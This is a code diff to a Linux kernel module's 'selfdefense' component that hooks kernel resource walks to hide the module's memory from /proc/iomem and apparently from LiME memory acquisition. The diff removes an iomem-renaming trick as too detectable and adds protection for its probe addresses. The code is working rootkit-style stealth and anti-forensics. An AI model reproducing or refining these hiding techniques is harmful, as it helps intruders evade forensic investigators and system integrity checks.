@@ -551,6 +551,13 @@ static notrace int sd_iomem_filter(struct resource *res, void *arg)
 
     if (!res) return 0;
 
+    /* Never drop or rename the coarse "System RAM" resource: module pages
+     * are inside it, and /proc/iomem showing a missing/Reserved System RAM
+     * block is a far louder tamper oracle than the generic range itself.
+     * Module-specific hiding is done at the page/read layers. */
+    if (res->name && strcmp(res->name, "System RAM") == 0)
+        return ctx->real_cb(res, ctx->real_arg);
+
     sd_module_phys_range(&mod_start, &mod_end);
 
     if (!mod_end ||
@@ -569,47 +576,6 @@ static notrace int hook_walk_iomem_res_desc(unsigned long desc,
     struct sd_iomem_ctx ctx = { .real_cb = func, .real_arg = arg };
     return orig_walk_iomem_res_desc(desc, flags, start, end,
                                     &ctx, sd_iomem_filter);
-}
-
-extern struct resource iomem_resource;
-
-static rwlock_t *sd_resource_lock = NULL;
-
-static const char *iomem_saved_name = NULL;
-static struct resource *iomem_poisoned = NULL;
-
-static notrace void sd_poison_iomem(void)
-{
-    unsigned long mod_phys = 0, mod_phys_end = 0;
-    struct resource *r;
-
-    if (!sd_resource_lock) return;
-
-    sd_module_phys_range(&mod_phys, &mod_phys_end);
-    if (!mod_phys) return;
-
-    read_lock(sd_resource_lock);
-    for (r = iomem_resource.child; r; r = r->sibling) {
-        if (r->name &&
-            strcmp(r->name, "System RAM") == 0 &&
-            (unsigned long)r->start <= mod_phys &&
-            (unsigned long)r->end   >= mod_phys) {
-            iomem_saved_name = r->name;
-            iomem_poisoned   = r;
-            WRITE_ONCE(r->name, "Reserved");
-            break;
-        }
-    }
-    read_unlock(sd_resource_lock);
-}
-
-static notrace void sd_restore_iomem(void)
-{
-    if (iomem_poisoned && iomem_saved_name) {
-        WRITE_ONCE(iomem_poisoned->name, iomem_saved_name);
-        iomem_poisoned   = NULL;
-        iomem_saved_name = NULL;
-    }
 }
 
 #define SD_MAX_MOD_PAGES 4096
@@ -1104,6 +1070,7 @@ static int sd_rp_install_one(struct kretprobe *rp, const char *sym,
 
     if (!addr)
         return -ENOENT;
+    sd_protect_addr_named(addr, sym);
     memset(rp, 0, sizeof(*rp));
     rp->kp.addr        = (kprobe_opcode_t *)addr;
     rp->entry_handler  = entry;
@@ -1296,6 +1263,7 @@ static void sd_kret_install_one(struct kretprobe *kr, const char *sym,
     unsigned long addr = (unsigned long)resolve_sym(sym);
     if (!addr)
         return;
+    sd_protect_addr_named(addr, sym);
     memset(kr, 0, sizeof(*kr));
     kr->kp.addr        = (kprobe_opcode_t *)addr;
     kr->kp.post_handler = NULL;   /* mandatory OPTPROBES suppressor via kretprobe */
@@ -1352,7 +1320,6 @@ notrace int selfdefense_init(void)
     /* nch_self range is set by sd_init_self_range() in module init */
 
 
-    sd_resource_lock = (rwlock_t *)resolve_sym("resource_lock");
     /* v8.6 (F1/SD-2): NULL-safe — if resolution fails the hook keeps
      * snapshot semantics (pre-v8.6 behavior). */
     sd_text_mutex = (struct mutex *)resolve_sym("text_mutex");
@@ -1390,15 +1357,12 @@ notrace int selfdefense_init(void)
 #endif
     sd_lime_write_install();
 
-    sd_poison_iomem();
-
     return 0;
 #endif
 }
 
 notrace void selfdefense_exit(void)
 {
-    sd_restore_iomem();
     sd_copy_mc_kprobe_remove();
     sd_copy_page_kprobe_remove();
     sd_lime_write_remove();
